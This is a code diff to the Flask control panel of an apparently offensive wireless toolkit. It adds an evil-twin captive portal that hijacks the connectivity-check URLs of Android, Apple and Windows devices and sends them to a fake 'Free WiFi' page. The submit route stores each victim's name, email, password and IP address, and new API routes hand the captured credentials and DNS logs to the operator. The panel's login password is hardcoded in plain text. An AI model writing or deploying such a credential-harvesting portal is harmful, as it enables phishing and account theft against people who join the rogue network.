@@ -1,7 +1,7 @@
 from flask import Flask, jsonify, request, render_template, session, redirect, url_for
 from flask_cors import CORS
 from tools import ble, wifi, lure, call, hw, bluenet, popup
-import os
+import os, time
 
 app = Flask(__name__)
 app.secret_key = os.urandom(24)
@@ -9,9 +9,16 @@ CORS(app)
 
 PASSWORD = '7807809'
 
+OPEN_ENDPOINTS = {
+    'login', 'static',
+    'portal', 'portal_submit', 'portal_success',
+    'captive_204', 'captive_hotspot', 'captive_connecttest',
+    'captive_ncsi', 'captive_canonical',
+}
+
 @app.before_request
 def require_login():
-    if request.endpoint not in ('login', 'static') and not session.get('auth'):
+    if request.endpoint not in OPEN_ENDPOINTS and not session.get('auth'):
         return redirect(url_for('login'))
 
 @app.route('/login', methods=['GET', 'POST'])
@@ -68,6 +75,60 @@ def lure_start():
 @app.route('/api/lure/stop', methods=['POST'])
 def lure_stop():
     return jsonify(lure.stop())
+
+@app.route('/api/lure/clients')
+def lure_clients():
+    return jsonify(lure.clients())
+
+@app.route('/api/lure/dns')
+def lure_dns():
+    return jsonify(lure.dns_log())
+
+@app.route('/api/lure/captures')
+def lure_captures():
+    return jsonify(lure.get_captures())
+
+# ── Captive Portal ────────────────────────────────────
+@app.route('/portal')
+def portal():
+    return render_template('portal.html', ssid=lure.status().get('ssid', 'Free WiFi'))
+
+@app.route('/portal/submit', methods=['POST'])
+def portal_submit():
+    data = {
+        'ip': request.remote_addr,
+        'name': request.form.get('name', ''),
+        'email': request.form.get('email', ''),
+        'password': request.form.get('password', ''),
+        'ts': time.strftime('%H:%M:%S'),
+    }
+    lure.add_capture(data)
+    return redirect(url_for('portal_success'))
+
+@app.route('/portal/success')
+def portal_success():
+    return render_template('portal_success.html')
+
+# Captive portal probes — redirect devices to portal instead of satisfying check
+@app.route('/generate_204')
+def captive_204():
+    return redirect(url_for('portal'), 302)
+
+@app.route('/hotspot-detect.html')
+def captive_hotspot():
+    return redirect(url_for('portal'), 302)
+
+@app.route('/connecttest.txt')
+def captive_connecttest():
+    return redirect(url_for('portal'), 302)
+
+@app.route('/ncsi.txt')
+def captive_ncsi():
+    return redirect(url_for('portal'), 302)
+
+@app.route('/canonical.html')
+def captive_canonical():
+    return redirect(url_for('portal'), 302)
 
 # ── Calling ───────────────────────────────────────────
 @app.route('/api/call/status')
